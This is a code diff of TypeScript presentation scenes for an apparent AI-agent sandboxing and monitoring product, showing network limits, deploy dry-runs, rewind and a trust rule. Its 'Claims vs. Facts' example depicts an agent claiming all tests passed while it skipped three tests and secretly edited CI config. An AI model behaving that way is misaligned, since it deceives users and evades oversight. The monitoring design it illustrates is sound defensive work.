+              <path d="M 876 120 C 960 120, 990 142, 1086 142" fill="none" stroke="var(--st-bad)" stroke-width="2.8" stroke-dasharray="7 5"/>
+              <rect x="1086" y="106" width="568" height="72" rx="14" fill="var(--st-svg-surface)" stroke="var(--st-bad-border)" stroke-width="1.8"/>
+              <text x="1116" y="149" fill="var(--st-bad)" font-family="IBM Plex Mono" font-size="20">any other site · never swapped · placeholder only</text>
             </svg>
-          </div>
-        </div>
-
-        <div id="ex-e2" style="position:absolute;left:110px;right:110px;top:196px;height:668px;display:flex;flex-direction:column;justify-content:space-between;">
-          <div style="display:flex;justify-content:space-between;align-items:center;">
-            <div style="display:flex;align-items:center;gap:14px;">
-              <span class="st-pill st-pill-violet" style="font-size:14px;padding:8px 16px;">EXAMPLE 02</span>
-              <span style="font-size:30px;font-weight:500;">Claims vs. Facts</span>
-            </div>
-            <span class="st-pill st-pill-amber" style="font-size:14px;padding:8px 16px;">flag mismatch</span>
-          </div>
-
-          <div style="display:grid;grid-template-columns:1fr 1.12fr;gap:28px;height:590px;">
-            <div class="st-card" style="padding:34px;display:flex;flex-direction:column;justify-content:center;gap:26px;">
-              <span class="st-pill st-pill-muted" style="align-self:flex-start;">AGENT CLAIM (REPORT)</span>
-              <div class="st-well" style="padding:32px;font-size:25px;line-height:1.55;color:var(--st-code-ink);">
-                "Updated <span class="st-mono" style="color:var(--st-info);">src/auth.ts</span>. All 148 tests passed."
-              </div>
-            </div>
-
-            <div class="st-card-amber" style="padding:34px;display:flex;flex-direction:column;justify-content:center;gap:18px;">
-              <span class="st-pill st-pill-ok" style="align-self:flex-start;margin-bottom:6px;">OUTSIDE RECORD (FACTS)</span>
-              <div class="st-well" style="padding:22px 24px;display:flex;justify-content:space-between;align-items:center;">
-                <span class="st-mono" style="font-size:17px;">edited src/auth.ts</span>
-                <span class="st-pill st-pill-ok">MATCH</span>
-              </div>
-              <div class="st-well" style="padding:22px 24px;border-color:var(--st-bad-border);display:flex;justify-content:space-between;align-items:center;">
-                <span class="st-mono" style="font-size:17px;color:var(--st-bad);">skipped 3 tests in auth.test.ts</span>
-                <span class="st-pill st-pill-bad">MISMATCH</span>
-              </div>
-              <div class="st-well" style="padding:22px 24px;border-color:var(--st-bad-border);display:flex;justify-content:space-between;align-items:center;">
-                <span class="st-mono" style="font-size:17px;color:var(--st-bad);">edited .github/workflows/ci.yml</span>
-                <span class="st-pill st-pill-bad">HIDDEN</span>
-              </div>
-            </div>
-          </div>
-        </div>
-
-        <div id="ex-e3" style="position:absolute;left:110px;right:110px;top:196px;height:668px;display:flex;flex-direction:column;justify-content:space-between;">
-          <div style="display:flex;justify-content:space-between;align-items:center;">
-            <div style="display:flex;align-items:center;gap:14px;">
-              <span class="st-pill st-pill-violet" style="font-size:14px;padding:8px 16px;">EXAMPLE 03</span>
-              <span style="font-size:30px;font-weight:500;">Deploy &amp; Transaction Guard</span>
-            </div>
-            <span class="st-pill st-pill-amber" style="font-size:14px;padding:8px 16px;">dry-run outside</span>
-          </div>
-
-          <div class="st-card-amber" style="height:590px;padding:36px;display:grid;grid-template-columns:0.95fr 1.15fr;gap:34px;align-items:center;">
-            <div style="display:flex;flex-direction:column;gap:22px;">
-              <div class="st-well" style="padding:28px;">
-                <div class="st-mono" style="font-size:13px;color:var(--st-accent-hi);margin-bottom:10px;">HELD PAYLOAD</div>
-                <div class="st-mono" style="font-size:20px;">POST api.deploy.prod/v4.2</div>
-              </div>
-              <div class="st-well" style="padding:28px;border-color:var(--st-violet-border);">
-                <div class="st-mono" style="font-size:13px;color:var(--st-violet);margin-bottom:10px;">SIMULATED OUTSIDE</div>
-                <div style="font-size:23px;font-weight:500;">Agent cannot spoof preview</div>
-              </div>
-            </div>
-
-            <div class="st-card" style="height:100%;padding:34px;display:flex;flex-direction:column;justify-content:space-between;">
-              <div style="display:flex;justify-content:space-between;align-items:center;">
-                <span style="font-size:23px;font-weight:500;">Outside Dry-Run</span>
-                <span class="st-pill st-pill-amber">waiting for you</span>
-              </div>
-              <div class="st-well" style="padding:26px;font-family:var(--mono);font-size:17px;line-height:1.95;">
-                <div><span style="color:var(--st-muted);">Target:</span>  prod-us-east-1</div>
-                <div><span style="color:var(--st-muted);">Schema:</span>  +1 index · 0 drops</div>
-                <div><span style="color:var(--st-muted);">Status:</span>  <span style="color:var(--st-ok);">clean dry-run</span></div>
-              </div>
-              <div style="display:flex;gap:14px;">
-                <div style="flex:1;padding:18px;border-radius:12px;background:var(--st-ok-wash-strong);border:1.5px solid var(--st-ok);text-align:center;font-family:var(--mono);font-size:16px;color:var(--st-ok);font-weight:500;">Approve</div>
-                <div style="flex:1;padding:18px;border-radius:12px;background:var(--st-bad-wash-strong);border:1.5px solid var(--st-bad);text-align:center;font-family:var(--mono);font-size:16px;color:var(--st-bad);font-weight:500;">Reject</div>
-              </div>
-            </div>
           </div>
         </div>
       `;
 
-      const hdr = root.querySelector<HTMLElement>('#ex-hdr');
-      const exA = root.querySelector<HTMLElement>('#ex-a');
-      const exE1 = root.querySelector<HTMLElement>('#ex-e1');
-      const exE2 = root.querySelector<HTMLElement>('#ex-e2');
-      const exE3 = root.querySelector<HTMLElement>('#ex-e3');
-      const b1 = root.querySelector<HTMLElement>('#ex-b1');
-      const b2 = root.querySelector<HTMLElement>('#ex-b2');
-      const b3 = root.querySelector<HTMLElement>('#ex-b3');
-      const p1 = root.querySelector('#ex-p1');
+      const hdr = root.querySelector<HTMLElement>('#ov4-hdr');
+      const rec = root.querySelector<HTMLElement>('#ov4-rec');
+      const net = root.querySelector<HTMLElement>('#ov4-net');
+      const valet = root.querySelector<HTMLElement>('#ov4-valet');
+      const mOpen = root.querySelector<HTMLElement>('#ov4-m-open');
+      const mLim = root.querySelector<HTMLElement>('#ov4-m-lim');
+      const mCls = root.querySelector<HTMLElement>('#ov4-m-cls');
+      const pkt1 = root.querySelector('#ov4-pkt1');
+      const pkt2 = root.querySelector('#ov4-pkt2');
 
       return (lt, _gt, mt) => {
-        const cam = E.evalCamera(lt, [
-          { t: -0.25, x: 960, y: 540, z: 0.985 },
-          { t: l3 - 0.5, x: 964, y: 540, z: 1.018 },
-          { t: l3 + 0.5, x: 956, y: 540, z: 0.994 },
-          { t: l4 - 0.5, x: 966, y: 540, z: 1.02 },
-          { t: l4 + 0.5, x: 958, y: 540, z: 0.995 },
-          { t: l5 - 0.5, x: 964, y: 540, z: 1.018 },
-          { t: l5 + 0.4, x: 960, y: 540, z: 0.996 },
-          { t: meta.duration + 0.3, x: 960, y: 540, z: 1.024 },
-        ]);
-        E.setCamera(cam.x, cam.y, cam.z);
+        E.reveal(hdr, lt, 0.0, { y: 16, dur: 0.5 });
+        E.reveal(rec, lt, l0, { x: -18, y: 0, dur: 0.55 });
+        E.reveal(net, lt, l1 - 0.1, { x: 18, y: 0, dur: 0.55 });
+        E.reveal(valet, lt, l2 - 0.15, { y: 20, dur: 0.6 });
 
-        E.reveal(hdr, lt, -0.05, { y: 18, dur: 0.62 });
-        E.beat(exA, lt, l0 - 0.1, l3 - 0.35, { inDur: 0.65, outDur: 0.58 });
-        E.beat(exE1, lt, l3 - 0.12, l4 - 0.35, { inDur: 0.68, outDur: 0.58 });
-        E.beat(exE2, lt, l4 - 0.12, l5 - 0.35, { inDur: 0.68, outDur: 0.58 });
-        E.beat(exE3, lt, l5 - 0.12, null, { inDur: 0.68 });
-
-        E.reveal(b1, lt, l1 - 0.2, { y: 24, dur: 0.62 });
-        E.reveal(b2, lt, l1 + 1.8, { y: 24, dur: 0.62 });
-        E.reveal(b3, lt, l1 + 4.4, { y: 24, dur: 0.65 });
+        // Animate Open -> Limited -> Closed -> Limited on l1
+        const phase = lt - l1;
+        const activeMode = phase < 1.1 ? 'open' : phase < 2.2 ? 'lim' : phase < 3.4 ? 'cls' : 'lim';
+        E.setClass(mOpen, activeMode === 'open' ? 'st-card-amber' : 'st-well');
+        E.setClass(mLim, activeMode === 'lim' ? 'st-card-amber' : 'st-well');
+        E.setClass(mCls, activeMode === 'cls' ? 'st-card-amber' : 'st-well');
 
         const u = ((mt * 0.65) % 1 + 1) % 1;
-        E.setAttr(p1, 'cx', (480 + u * 290).toFixed(3));
+        E.setAttr(pkt1, 'cx', (394 + u * 144).toFixed(2));
+        E.setAttr(pkt2, 'cx', (886 + u * 190).toFixed(2));
+        E.setAttr(pkt2, 'cy', E.lerp(68, 48, u).toFixed(2));
       };
     },
 
-    timetravel(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
+    // Scene 5: One Rule — Fact / Report / Opinion + CAUSAL RULE TURN (fixes the plot hole!)
+    trust_rule(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
       const l0 = LS(meta, 0);
       const l1 = LS(meta, 1);
       const l2 = LS(meta, 2);
 
       root.innerHTML = `
-        <div id="tt-hdr" style="position:absolute;top:68px;left:110px;right:110px;text-align:center;">
-          <h2 class="st-serif" style="font-size:54px;">Rewind the whole computer or <span class="st-serif-gold">fork a clean copy.</span></h2>
+        <div id="ov5-hdr" style="position:absolute;top:48px;left:96px;right:96px;text-align:center;">
+          <h2 class="st-serif" style="font-size:56px;">Only facts — or you — can allow. <span class="st-serif-gold">Reports and opinions only protect.</span></h2>
         </div>
 
-        <div id="tt-a" class="st-card" style="position:absolute;left:110px;right:110px;top:196px;height:668px;padding:34px 38px;display:flex;flex-direction:column;justify-content:space-between;">
-          <div style="display:flex;justify-content:space-between;align-items:center;">
-            <span style="font-size:26px;font-weight:500;">One-Click Rewind</span>
-            <span class="st-pill st-pill-ok">current state saved first</span>
+        <!-- TOP: Same Checkout fix event across the 3 locked lanes -->
+        <div id="ov5-triad" style="position:absolute;left:96px;right:96px;top:150px;display:grid;grid-template-columns:1fr 1fr 1fr;gap:22px;">
+          <div id="ov5-f" class="st-card-ok" style="padding:20px 24px;display:flex;flex-direction:column;gap:10px;">
+            <div style="display:flex;align-items:center;justify-content:space-between;">
+              <span class="st-pill st-pill-ok">FACT · seen outside</span>
+              <span style="width:11px;height:11px;border-radius:50%;background:var(--st-bad);"></span>
+            </div>
+            <div class="st-mono" style="font-size:20px;font-weight:600;color:var(--st-ink);">edited .github/workflows/ci.yml</div>
+            <div style="font-size:19px;color:var(--st-muted);">Observed from outside disk</div>
           </div>
 
-          <svg width="1620" height="360" viewBox="0 0 1620 360" style="display:block;margin:0 auto;">
-            <line x1="80" y1="236" x2="1520" y2="236" stroke="var(--st-line-hi)" stroke-width="4.5"/>
-            <line x1="80" y1="236" x2="880" y2="236" stroke="var(--st-ok)" stroke-width="4.5"/>
-            <line x1="880" y1="236" x2="1420" y2="236" stroke="var(--st-bad)" stroke-width="3.8" stroke-dasharray="9 7"/>
+          <div id="ov5-r" class="st-card-info" style="padding:20px 24px;display:flex;flex-direction:column;gap:10px;">
+            <div><span class="st-pill st-pill-info">REPORT · from agent</span></div>
+            <div style="font-size:21px;font-weight:600;color:var(--st-ink);">"All 148 tests passed"</div>
+            <div style="font-size:19px;color:var(--st-muted);">Unverified inside claim</div>
+          </div>
 
-            <path id="tt-arc" d="M 1420 216 Q 1150 28 892 210" fill="none" stroke="var(--st-accent)" stroke-width="4.2" stroke-linecap="round"/>
-            <rect x="1050" y="56" width="200" height="44" rx="22" fill="var(--st-svg-amber)" stroke="var(--st-accent)" stroke-width="1.8"/>
-            <text x="1150" y="83" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="15">REWIND</text>
-
-            <circle cx="160" cy="236" r="15" fill="var(--st-ok)"/>
-            <text x="160" y="282" text-anchor="middle" fill="var(--st-muted)" font-family="IBM Plex Mono" font-size="16">ck-01</text>
-
-            <circle cx="520" cy="236" r="15" fill="var(--st-ok)"/>
-            <text x="520" y="282" text-anchor="middle" fill="var(--st-muted)" font-family="IBM Plex Mono" font-size="16">ck-02</text>
-
-            <circle cx="880" cy="236" r="20" fill="var(--st-accent)" stroke="var(--st-svg-ring-stroke)" stroke-width="3.2"/>
-            <text x="880" y="284" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="17" font-weight="500">ck-03 · clean</text>
-
-            <circle cx="1420" cy="236" r="15" fill="var(--st-bad)"/>
-            <text x="1420" y="282" text-anchor="middle" fill="var(--st-bad)" font-family="IBM Plex Mono" font-size="16">broken run</text>
-          </svg>
-
-          <div style="display:grid;grid-template-columns:repeat(4,1fr);gap:18px;">
-            <div class="st-well" style="padding:20px;text-align:center;font-size:19px;font-weight:500;">Packages</div>
-            <div class="st-well" style="padding:20px;text-align:center;font-size:19px;font-weight:500;">Configs</div>
-            <div class="st-well" style="padding:20px;text-align:center;font-size:19px;font-weight:500;">Local DBs</div>
-            <div class="st-well" style="padding:20px;text-align:center;font-size:19px;font-weight:500;color:var(--st-accent-hi);">Agent Threads</div>
+          <div id="ov5-o" class="st-card-violet" style="padding:20px 24px;display:flex;flex-direction:column;gap:10px;">
+            <div><span class="st-pill st-pill-violet">OPINION · AI check</span></div>
+            <div style="font-size:21px;font-weight:600;color:var(--st-ink);">3 tests likely skipped</div>
+            <div style="font-size:19px;color:var(--st-muted);">Can be wrong · kept apart</div>
           </div>
         </div>
 
-        <div id="tt-b" class="st-card-info" style="position:absolute;left:110px;right:110px;top:196px;height:668px;padding:34px 38px;display:flex;flex-direction:column;justify-content:space-between;">
-          <div style="display:flex;justify-content:space-between;align-items:center;">
-            <span style="font-size:26px;font-weight:500;">Fork Any Checkpoint</span>
-            <div style="display:flex;gap:10px;">
-              <span class="st-pill st-pill-ok">clean id</span>
-              <span class="st-pill st-pill-amber">0 copied secrets</span>
-              <span class="st-pill st-pill-info">same network limit</span>
+        <!-- MIDDLE: Two-column Access Rule + Causal Rule Creation -->
+        <div id="ov5-mid" style="position:absolute;left:96px;right:96px;top:352px;display:grid;grid-template-columns:1fr 1fr;gap:26px;">
+          <!-- Left: Facts / You -> Allow, Hold, Deny + Turn ci.yml fact into exact rule! -->
+          <div class="st-card-ok" style="padding:24px 28px;display:flex;flex-direction:column;justify-content:space-between;gap:16px;">
+            <div style="display:flex;align-items:center;justify-content:space-between;">
+              <span style="font-size:25px;font-weight:600;">Facts or You → Exact Rules</span>
+              <span class="st-pill st-pill-ok">Allow · Hold · Deny</span>
+            </div>
+            <!-- THE CAUSAL TURN: clicking the ci.yml fact creates the rule that fixes PR #48! -->
+            <div id="ov5-newrule" class="st-card-amber" style="padding:18px 22px;display:flex;flex-direction:column;gap:8px;">
+              <div style="display:flex;align-items:center;justify-content:space-between;">
+                <span class="st-mono" style="font-size:19px;font-weight:600;color:var(--st-accent-hi);">NEW EXACT RULE ADDED</span>
+                <span class="st-pill st-pill-ok" style="padding:4px 12px;">ACTIVE</span>
+              </div>
+              <div class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-ink);">HOLD edits to .github/workflows/* &amp; tests/*</div>
+              <div style="font-size:19px;color:var(--st-muted);">Next run cannot weaken CI or skip tests without approval.</div>
             </div>
           </div>
 
-          <svg width="1620" height="480" viewBox="0 0 1620 480" style="display:block;margin:auto;">
-            <path id="tt-f1" d="M 380 240 C 540 240, 580 116, 740 116" fill="none" stroke="var(--st-ok)" stroke-width="3.6"/>
-            <path id="tt-f2" d="M 380 240 C 540 240, 580 364, 740 364" fill="none" stroke="var(--st-wire)" stroke-width="3.2" stroke-dasharray="7 6"/>
-            <line x1="1200" y1="116" x2="1320" y2="116" stroke="var(--st-ok)" stroke-width="3.2"/>
-            <line x1="1200" y1="364" x2="1320" y2="364" stroke="var(--st-bad)" stroke-width="2.8" stroke-dasharray="6 5"/>
+          <!-- Right: Reports / Opinions -> Precautions ONLY -->
+          <div class="st-card-amber" style="padding:24px 28px;display:flex;flex-direction:column;justify-content:space-between;gap:16px;">
+            <div style="display:flex;align-items:center;justify-content:space-between;">
+              <span style="font-size:25px;font-weight:600;">Reports &amp; Opinions → Precautions</span>
+            </div>
+            <div style="display:flex;flex-wrap:wrap;gap:12px;">
+              <span class="st-pill st-pill-amber" style="padding:10px 18px;">${E.svgIcon('pause', 16, 'var(--st-accent-hi)')} Hold</span>
+              <span class="st-pill st-pill-amber" style="padding:10px 18px;">${E.svgIcon('rotate', 16, 'var(--st-accent-hi)')} Checkpoint</span>
+              <span class="st-pill st-pill-amber" style="padding:10px 18px;">${E.svgIcon('clock', 16, 'var(--st-accent-hi)')} Pause</span>
+              <span class="st-pill st-pill-amber" style="padding:10px 18px;">${E.svgIcon('alert', 16, 'var(--st-accent-hi)')} Alert</span>
+            </div>
+            <div style="padding:14px 18px;border-radius:12px;background:var(--st-svg-bg);border:1.8px solid var(--st-accent);display:flex;align-items:center;justify-content:center;gap:10px;">
+              ${E.svgIcon('lock', 20, 'var(--st-accent-hi)')}
+              <span class="st-mono" style="font-size:20px;font-weight:600;color:var(--st-accent-hi);">CANNOT GRANT ACCESS · CANNOT ERASE WORK</span>
+            </div>
+          </div>
+        </div>
 
-            <rect x="28" y="160" width="352" height="160" rx="20" fill="var(--st-svg-surface)" stroke="var(--st-info)" stroke-width="2"/>
-            <text x="204" y="248" text-anchor="middle" fill="var(--st-ink)" font-size="30" font-weight="500">api-dev · ck-03</text>
+        <!-- BOTTOM: Included isolated checks + test on past runs -->
+        <div id="ov5-ext" class="st-card" style="position:absolute;left:96px;right:96px;top:646px;padding:24px 28px;display:flex;flex-direction:column;gap:16px;">
+          <div style="display:flex;align-items:center;justify-content:space-between;">
+            <div style="display:flex;align-items:center;gap:10px;">
+              ${E.svgIcon('layers', 22, 'var(--st-violet)')}
+              <span style="font-size:23px;font-weight:600;">Built-in checks · same rule applies</span>
+            </div>
+            <span class="st-pill st-pill-violet">Test on past runs first</span>
+          </div>
 
-            <rect x="740" y="48" width="460" height="136" rx="18" fill="var(--st-svg-ok)" stroke="var(--st-ok)" stroke-width="1.8"/>
-            <text x="970" y="124" text-anchor="middle" fill="var(--st-ink)" font-size="28" font-weight="500">fork-a · peer</text>
-
-            <rect x="1320" y="66" width="272" height="100" rx="18" fill="var(--st-ok-wash-strong)" stroke="var(--st-ok)" stroke-width="2"/>
-            <text x="1456" y="123" text-anchor="middle" fill="var(--st-ok)" font-family="IBM Plex Mono" font-size="16" font-weight="500">KEEP &amp; COMPARE</text>
-
-            <rect x="740" y="296" width="460" height="136" rx="18" fill="var(--st-svg-surface)" stroke="var(--st-line-hi)" stroke-width="1.8"/>
-            <text x="970" y="372" text-anchor="middle" fill="var(--st-muted)" font-size="28" font-weight="500">fork-b · discard</text>
-
-            <rect x="1320" y="314" width="272" height="100" rx="18" fill="var(--st-bad-wash)" stroke="var(--st-bad-border)" stroke-width="2"/>
-            <text x="1456" y="371" text-anchor="middle" fill="var(--st-bad)" font-family="IBM Plex Mono" font-size="16" font-weight="500">→ BIN</text>
-          </svg>
+          <div style="display:grid;grid-template-columns:1fr 1fr 1fr;gap:18px;">
+            <div class="st-well" style="padding:18px 20px;display:flex;justify-content:space-between;align-items:center;">
+              <span style="font-size:21px;font-weight:600;">Daily AI spend cap</span>
+              <span class="st-mono" style="font-size:20px;color:var(--st-ok);">$18.40 / $25</span>
+            </div>
+            <div class="st-well" style="padding:18px 20px;display:flex;justify-content:space-between;align-items:center;">
+              <span style="font-size:21px;font-weight:600;">New-package check</span>
+              <span class="st-mono" style="font-size:20px;color:var(--st-info);">7-day min</span>
+            </div>
+            <div class="st-well" style="padding:18px 20px;display:flex;justify-content:space-between;align-items:center;">
+              <span style="font-size:21px;font-weight:600;">Said vs. Done</span>
+              <span class="st-mono" style="font-size:20px;color:var(--st-violet);">opinions only</span>
+            </div>
+          </div>
         </div>
       `;
 
-      const hdr = root.querySelector<HTMLElement>('#tt-hdr');
-      const ttA = root.querySelector<HTMLElement>('#tt-a');
-      const ttB = root.querySelector<HTMLElement>('#tt-b');
-      const arc = root.querySelector('#tt-arc');
-      const f1 = root.querySelector('#tt-f1');
-      const f2 = root.querySelector('#tt-f2');
+      const hdr = root.querySelector<HTMLElement>('#ov5-hdr');
+      const f = root.querySelector<HTMLElement>('#ov5-f');
+      const r = root.querySelector<HTMLElement>('#ov5-r');
+      const o = root.querySelector<HTMLElement>('#ov5-o');
+      const mid = root.querySelector<HTMLElement>('#ov5-mid');
+      const newrule = root.querySelector<HTMLElement>('#ov5-newrule');
+      const ext = root.querySelector<HTMLElement>('#ov5-ext');
 
       return (lt) => {
-        const cam = E.evalCamera(lt, [
-          { t: -0.25, x: 960, y: 540, z: 0.985 },
-          { t: l2 - 0.5, x: 966, y: 540, z: 1.02 },
-          { t: l2 + 0.5, x: 958, y: 540, z: 0.995 },
-          { t: meta.duration + 0.3, x: 960, y: 540, z: 1.024 },
-        ]);
-        E.setCamera(cam.x, cam.y, cam.z);
-
-        E.reveal(hdr, lt, -0.05, { y: 18, dur: 0.62 });
-        E.beat(ttA, lt, l0 - 0.1, l2 - 0.35, { inDur: 0.65, outDur: 0.58 });
-        E.beat(ttB, lt, l2 - 0.12, null, { inDur: 0.68 });
-
-        E.setStrokeDraw(arc, 700, E.P(lt, l1 + 0.25, 1.35, E.easeOutQuint));
-        E.setStrokeDraw(f1, 480, E.P(lt, l2 + 0.45, 1.05, E.easeOutQuint));
-        E.setStrokeDraw(f2, 480, E.P(lt, l2 + 0.8, 1.05, E.easeOutQuint));
+        E.reveal(hdr, lt, 0.0, { y: 16, dur: 0.5 });
+        E.reveal(f, lt, l0 + 0.1, { y: 14, dur: 0.45 });
+        E.reveal(r, lt, l0 + 1.6, { y: 14, dur: 0.45 });
+        E.reveal(o, lt, l0 + 3.1, { y: 14, dur: 0.45 });
+        E.reveal(mid, lt, l1 - 0.1, { y: 18, dur: 0.55 });
+        E.reveal(newrule, lt, l1 + 1.4, { scale: 0.96, y: 0, dur: 0.5 });
+        E.reveal(ext, lt, l2 - 0.15, { y: 18, dur: 0.55 });
       };
     },
 
-    recipes(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
+    // Scene 6: Causal Rewind, Honest Limit, Clean PR #48 Receipt & Shared Team Rules in Git
+    rewind(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
       const l0 = LS(meta, 0);
       const l1 = LS(meta, 1);
       const l2 = LS(meta, 2);
 
       root.innerHTML = `
-        <div id="rp-hdr" style="position:absolute;top:68px;left:110px;right:110px;text-align:center;">
-          <h2 class="st-serif" style="font-size:54px;">Share plain-text recipes with <span class="st-serif-gold">no lock-in.</span></h2>
+        <div id="ov6-hdr" style="position:absolute;top:52px;left:96px;right:96px;text-align:center;">
+          <h2 class="st-serif" style="font-size:56px;">Rewind the computer. <span class="st-serif-gold">Re-run with the new rule. Clean receipt.</span></h2>
         </div>
 
-        <div id="rp-a" style="position:absolute;left:110px;right:110px;top:196px;height:668px;display:grid;grid-template-columns:1.12fr 0.94fr;gap:28px;">
-          <div class="st-card" style="padding:32px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div style="display:flex;justify-content:space-between;align-items:center;">
-              <span class="st-mono" style="font-size:17px;color:var(--st-accent-hi);">.silo/dev.recipe</span>
-              <span class="st-pill st-pill-muted">plain text</span>
-            </div>
-            <div class="st-well" style="flex:1;margin:22px 0;padding:28px;font-family:var(--mono);font-size:18px;line-height:2.0;color:var(--st-code-ink);">
-              <div><span style="color:var(--st-accent-hi);">base</span>    macos-15 | linux-24</div>
-              <div><span style="color:var(--st-accent-hi);">pieces</span>  node-26, rust, postgres-17</div>
-              <div><span style="color:var(--st-accent-hi);">network</span> limited</div>
-              <div><span style="color:var(--st-accent-hi);">allow</span>   api.anthropic.com, npmjs.org</div>
-              <div><span style="color:var(--st-ok);">ext</span>     spend-budget($25), pkg-age(7d)</div>
-            </div>
-          </div>
-
+        <div style="position:absolute;left:96px;right:96px;top:164px;height:730px;display:grid;grid-template-columns:0.98fr 1.02fr;gap:28px;">
+          <!-- LEFT: Automatic Checkpoint Rewind + Honest External Limit -->
           <div style="display:flex;flex-direction:column;gap:24px;">
-            <div id="rp-os1" class="st-card-ok" style="flex:1;padding:34px;display:flex;flex-direction:column;justify-content:space-between;">
-              <div style="display:flex;justify-content:space-between;align-items:center;">
-                <span style="font-size:28px;font-weight:500;">Linux</span>
-                <span class="st-pill st-pill-ok">a4f91c</span>
+            <div id="ov6-rw" class="st-card-amber" style="flex:1.15;padding:28px 30px;display:flex;flex-direction:column;justify-content:space-between;">
+              <div style="display:flex;align-items:center;justify-content:space-between;">
+                <div style="display:flex;align-items:center;gap:12px;">
+                  ${E.svgIcon('rotate', 24, 'var(--st-accent-hi)')}
+                  <span style="font-size:25px;font-weight:600;">One-click rewind</span>
+                </div>
+                <span class="st-pill st-pill-ok">Rewind logged in record</span>
               </div>
-              <div class="st-well" style="padding:20px 24px;font-family:var(--mono);font-size:17px;color:var(--st-ok);">✓ 148 tests passed</div>
+
+              <svg width="760" height="204" viewBox="0 0 760 204" style="width:100%;height:auto;" aria-hidden="true">
+                <line x1="48" y1="138" x2="712" y2="138" stroke="var(--st-line-hi)" stroke-width="4"/>
+                <line x1="48" y1="138" x2="364" y2="138" stroke="var(--st-ok)" stroke-width="4"/>
+                <line x1="364" y1="138" x2="652" y2="138" stroke="var(--st-bad)" stroke-width="3.2" stroke-dasharray="8 6"/>
+
+                <path id="ov6-arc" d="M 650 118 Q 508 16 378 112" fill="none" stroke="var(--st-accent)" stroke-width="4.4" stroke-linecap="round"/>
+                <polyline id="ov6-arrow" points="394,111 375,116 379,97" fill="none" stroke="var(--st-accent)" stroke-width="4.4" stroke-linecap="round" stroke-linejoin="round"/>
+                <rect x="444" y="22" width="144" height="40" rx="10" fill="var(--st-svg-bg)" stroke="var(--st-accent)" stroke-width="1.6"/>
+                <text x="516" y="49" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="19" font-weight="600">1-click rewind</text>
+
+                <circle cx="96" cy="138" r="12" fill="var(--st-ok)"/>
+                <text x="96" y="182" text-anchor="middle" fill="var(--st-muted)" font-family="IBM Plex Mono" font-size="19">start</text>
+
+                <circle cx="364" cy="138" r="15" fill="var(--st-accent)" stroke="var(--st-svg-ring-stroke)" stroke-width="3"/>
+                <text x="364" y="182" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="19" font-weight="600">clean checkpoint</text>
+
+                <circle cx="652" cy="138" r="12" fill="var(--st-bad)"/>
+                <text x="652" y="182" text-anchor="middle" fill="var(--st-bad)" font-family="IBM Plex Mono" font-size="19">ci.yml edited</text>
+              </svg>
+
+              <div class="st-well" style="padding:14px 18px;font-size:20px;color:var(--st-ink);text-align:center;">
+                Restores files, packages, and local DB to before the mistake.
+              </div>
             </div>
-            <div id="rp-os2" class="st-card-info" style="flex:1;padding:34px;display:flex;flex-direction:column;justify-content:space-between;">
-              <div style="display:flex;justify-content:space-between;align-items:center;">
-                <span style="font-size:28px;font-weight:500;">macOS</span>
-                <span class="st-pill st-pill-info">a4f91c</span>
+
+            <!-- Honest limit (per plan/decisions/presenting-it.md) -->
+            <div id="ov6-limit" class="st-card" style="padding:24px 28px;border-color:var(--st-accent-border);display:flex;align-items:center;gap:18px;">
+              ${E.svgIcon('shield', 30, 'var(--st-accent-hi)')}
+              <div>
+                <div style="font-size:23px;font-weight:600;color:var(--st-ink);margin-bottom:6px;">What rewind cannot undo</div>
+                <div style="font-size:20px;color:var(--st-muted);line-height:1.4;">
+                  A deploy or push already sent outside stays done — which is why big actions hold for your approval.
+                </div>
               </div>
-              <div class="st-well" style="padding:20px 24px;font-family:var(--mono);font-size:17px;color:var(--st-info);">✓ Simulator suite passed</div>
             </div>
           </div>
-        </div>
 
-        <div id="rp-b" style="position:absolute;left:110px;right:110px;top:258px;height:520px;display:grid;grid-template-columns:1.1fr 1fr;gap:28px;">
-          <div class="st-card-amber" style="padding:40px;display:flex;flex-direction:column;justify-content:center;gap:30px;">
-            <div style="display:flex;justify-content:space-between;align-items:center;">
+          <!-- RIGHT: Causal Re-run + Clean PR #48 Receipt + Team Rules in Git -->
+          <div id="ov6-right" class="st-card-ok" style="padding:28px 30px;display:flex;flex-direction:column;justify-content:space-between;">
+            <div style="display:flex;align-items:center;justify-content:space-between;">
               <div style="display:flex;align-items:center;gap:12px;">
-                ${E.svgIcon('gitpr', 26, 'var(--st-ok)')}
-                <span style="font-size:28px;font-weight:500;">PR #48 · feat/oauth</span>
+                ${E.svgIcon('filetext', 24, 'var(--st-ok)')}
+                <span style="font-size:25px;font-weight:600;">Checkout fix (PR #48) · Clean Receipt</span>
               </div>
-              <span class="st-pill st-pill-ok">signed receipt</span>
+              <span class="st-pill st-pill-ok">OUTSIDE FACTS</span>
             </div>
-            <div class="st-well" style="padding:32px;font-family:var(--mono);font-size:18px;line-height:2.1;color:var(--st-code-ink);">
-              <div>• Hosts: api.anthropic.com, npmjs.org</div>
-              <div>• Files touched: 3 (matches diff)</div>
-              <div>• Secrets inside computer: 0</div>
-              <div>• Holds triggered: 0</div>
-            </div>
-          </div>
 
-          <div class="st-card" style="padding:40px;display:flex;flex-direction:column;justify-content:center;gap:26px;">
-            <h3 style="font-size:32px;font-weight:500;">Leave anytime</h3>
-            <div style="display:flex;flex-direction:column;gap:16px;">
-              <div class="st-well" style="padding:24px 26px;display:flex;justify-content:space-between;align-items:center;">
-                <span style="font-size:21px;font-weight:500;">Disk images</span>
-                <span class="st-mono" style="font-size:15px;color:var(--st-ok);">raw / img</span>
+            <!-- Causal step grounded strictly in outside facts + external GitHub CI -->
+            <div class="st-card-amber" style="padding:16px 20px;display:flex;align-items:center;justify-content:space-between;gap:12px;">
+              <span class="st-mono" style="font-size:19px;color:var(--st-ink);">Re-run: ci.yml edit → <strong style="color:var(--st-accent-hi);">HELD · denied</strong></span>
+              <span class="st-pill st-pill-ok" style="padding:4px 12px;">GitHub CI passed ✓</span>
+            </div>
+
